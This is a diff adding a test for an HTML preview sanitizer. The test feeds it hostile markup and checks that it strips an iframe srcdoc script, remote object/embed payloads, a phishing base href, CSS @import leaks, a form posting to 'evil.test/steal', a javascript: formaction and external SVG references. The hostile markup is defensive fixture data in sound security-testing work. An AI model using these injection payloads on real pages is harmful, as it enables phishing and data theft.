@@ -180,4 +180,62 @@ describe('HTML preview DOM snapshot & sanitization', () => {
     })
     host.remove()
   })
+
+  it('strips iframe srcdoc, object, embed, untrusted base, form action, svg foreignObject/external use, and CSS @import', () => {
+    const hostileMarkup = `
+      <html>
+        <head>
+          <base href="https://evil.test/phish/">
+          <style>
+            @import url("https://evil.test/leak.css");
+            @import 'http://127.0.0.1:8080/x.css';
+            h1 { color: #222; }
+          </style>
+        </head>
+        <body>
+          <h1>Report Title</h1>
+          <iframe srcdoc="<script>alert(1)</script><p>frame</p>"></iframe>
+          <object data="https://evil.test/payload.swf"></object>
+          <embed src="https://evil.test/plugin">
+          <form action="https://evil.test/steal"><button formaction="javascript:alert(1)">Submit</button></form>
+          <svg viewBox="0 0 100 100">
+            <defs><circle id="local-dot" cx="10" cy="10" r="5" /></defs>
+            <foreignObject width="50" height="50"><div><p>foreign</p></div></foreignObject>
+            <use href="https://evil.test/sprite.svg#ext" />
+            <use xlink:href="//evil.test/other.svg#ext2" />
+            <use href="#local-dot" />
+          </svg>
+        </body>
+      </html>
+    `
+
+    // 1. Live DOM captureDocumentSnapshot
+    const doc = document.implementation.createHTMLDocument('Vector Test')
+    doc.documentElement.innerHTML = hostileMarkup.replace(/<\/?html>/gi, '')
+    for (const out of [
+      captureDocumentSnapshot(doc).html,
+      sanitizeSnapshotHtml(hostileMarkup),
+      stripUnsafeSnapshotMarkup(hostileMarkup),
+    ]) {
+      expect(out).toContain('Report Title')
+      expect(out).toContain('h1 { color: #222; }')
+      expect(out).toContain('href="#local-dot"')
+      expect(out).not.toMatch(/<iframe\b/i)
+      expect(out).not.toContain('srcdoc')
+      expect(out).not.toMatch(/<object\b/i)
+      expect(out).not.toMatch(/<embed\b/i)
+      expect(out).not.toMatch(/<base\b/i)
+      expect(out).not.toContain('evil.test/phish')
+      expect(out).not.toMatch(/\b(?:form)?action\s*=/i)
+      expect(out).not.toMatch(/<foreignobject\b/i)
+      expect(out).not.toContain('evil.test/sprite.svg')
+      expect(out).not.toContain('evil.test/other.svg')
+      expect(out).not.toMatch(/@import\b/i)
+    }
+
+    // Preserve trusted local asset <base href="html-asset://...">
+    const localBaseDoc = `<html><head><base href="html-asset://local/dir/"></head><body><img src="chart.png"></body></html>`
+    expect(sanitizeSnapshotHtml(localBaseDoc)).toContain('href="html-asset://local/dir/"')
+    expect(stripUnsafeSnapshotMarkup(localBaseDoc)).toContain('href="html-asset://local/dir/"')
+  })
 })
